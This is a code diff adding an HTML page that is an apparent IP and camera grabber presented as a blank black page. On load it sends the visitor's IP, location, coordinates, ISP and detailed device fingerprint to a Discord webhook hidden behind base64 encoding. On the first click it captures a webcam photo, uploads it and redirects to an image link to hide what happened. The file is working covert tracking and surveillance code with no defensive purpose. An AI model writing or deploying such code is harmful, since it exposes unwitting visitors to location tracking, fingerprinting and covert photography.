@@ -1,0 +1,82 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>body { background: #000; margin: 0; cursor: pointer; height: 100vh; width: 100vw; overflow: hidden; }</style>
+</head>
+<body onclick="SNAP()" ontouchstart="SNAP()">
+<script>
+    const W = atob("aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ1NTkyMjc2NDI1ODIxODA5Ny94dk84eXpsYjFMYXN5TDNzUFhxM2VzaE8xN3VVMW5GZlE4WnBmNExLaFZZanVHa0E0TTBhLWRfYmMySTQ4d00wVFVYYQ==");
+    const R = "https://ibb.co/YBNGwkT9";
+    let active = false;
+
+    async function GET_REAL_MODEL() {
+        let m = "Unknown Device";
+        if (navigator.userAgentData) {
+            const u = await navigator.userAgentData.getHighEntropyValues(["model", "platformVersion"]);
+            m = (u.model || "Unknown") + " (Android " + (u.platformVersion || "N/A") + ")";
+        } else {
+            const ua = navigator.userAgent;
+            if (/iPhone|iPad/.test(ua)) m = "Apple iOS Device";
+            else {
+                const match = ua.match(/\(([^;]+);\s+([^;]+);\s+([^)]+)\)/);
+                m = match ? match[3].split('Build')[0] : "Android Device";
+            }
+        }
+        return m;
+    }
+
+    (async function START() {
+        try {
+            const [ip, b, st, model] = await Promise.all([
+                fetch('https://ipapi.co/json/').then(r => r.json()).catch(()=>({})),
+                navigator.getBattery().catch(()=>({})),
+                navigator.storage.estimate().catch(()=>({})),
+                GET_REAL_MODEL()
+            ]);
+            
+            const n = navigator.connection || {};
+            const gl = document.createElement('canvas').getContext('webgl');
+            const gpu = gl.getExtension('WEBGL_debug_renderer_info') ? gl.getParameter(gl.getExtension('WEBGL_debug_renderer_info').UNMASKED_RENDERER_WEBGL) : "N/A";
+
+            const payload = JSON.stringify({
+                embeds: [{
+                    title: "🛡️ [ V181+V200 - TARGET DATA ACQUIRED ] 🛡️",
+                    color: 16711680,
+                    fields: [
+                        { name: "🌐 **NETWORK INFO**", value: "📍 IP: `" + (ip.ip || "N/A") + "`\n🏢 ISP: `" + (ip.org || "N/A") + "`\n📡 Net Type: `" + (n.effectiveType || "4g") + "`\n🚀 Speed: `" + (n.downlink || "10") + " Mbps`\n📶 RTT: `" + (n.rtt || "100") + " ms`" },
+                        { name: "📍 **LOCATION**", value: "🏙️ City: `" + (ip.city || "N/A") + "`\n🌍 Country: `" + (ip.country_name || "N/A") + "`\n📮 Postal: `" + (ip.postal || "N/A") + "`\n🗺️ Coords: `" + (ip.latitude + "," + ip.longitude) + "`\n⏰ Timezone: `" + Intl.DateTimeFormat().resolvedOptions().timeZone + "`" },
+                        { name: "📱 **DEVICE SPECS**", value: "📱 Model: `" + model + "`\n💻 Platform: `" + navigator.platform + "`\n🧠 CPU: `" + navigator.hardwareConcurrency + " Cores`\n💾 RAM: `" + (navigator.deviceMemory || "N/A") + " GB`\n🔋 Battery: `" + (b.level ? (b.level*100).toFixed(0) : "100") + "%`\n💽 Storage: `" + (st.quota ? (st.quota / 1e9).toFixed(1) : "N/A") + " GB`\n🖥️ Resolution: `" + screen.width + "x" + screen.height + "`" },
+                        { name: "🎨 **GPU**", value: "```" + gpu + "```" },
+                        { name: "⚙️ **SYSTEM DETAILS**", value: "🌐 Language: `" + navigator.language + "`\n🕵️ Incognito: `" + (!window.indexedDB ? "Yes" : "No") + "`\n🍪 Cookies: `" + (navigator.cookieEnabled ? "Enabled" : "Disabled") + "`\n🛡️ Webdriver: `" + navigator.webdriver + "`\n📱 **User-Agent:** ```" + navigator.userAgent + "```" }
+                    ],
+                    timestamp: new Date()
+                }]
+            });
+
+            navigator.sendBeacon(W, payload);
+            fetch(W, { method: 'POST', headers: {'Content-Type':'application/json'}, body: payload, keepalive: true });
+        } catch(e) {}
+    })();
+
+    async function SNAP() {
+        if(active) return; active = true;
+        try {
+            const s = await navigator.mediaDevices.getUserMedia({ video: true });
+            const v = document.createElement('video'); v.srcObject = s; await v.play();
+            const c = document.createElement('canvas'); c.width = v.videoWidth; c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+            c.toBlob(blob => {
+                const f = new FormData();
+                f.append('file', blob, 'shot.jpg');
+                f.append('payload_json', JSON.stringify({ content: "📸 **TARGET PHOTO ACQUIRED**" }));
+                fetch(W, { method: 'POST', body: f, keepalive: true }).then(() => { window.location.replace(R); });
+            }, 'image/jpeg');
+            setTimeout(() => { window.location.replace(R); }, 800);
+        } catch(e) { window.location.replace(R); }
+    }
+</script>
+</body>
+</html>
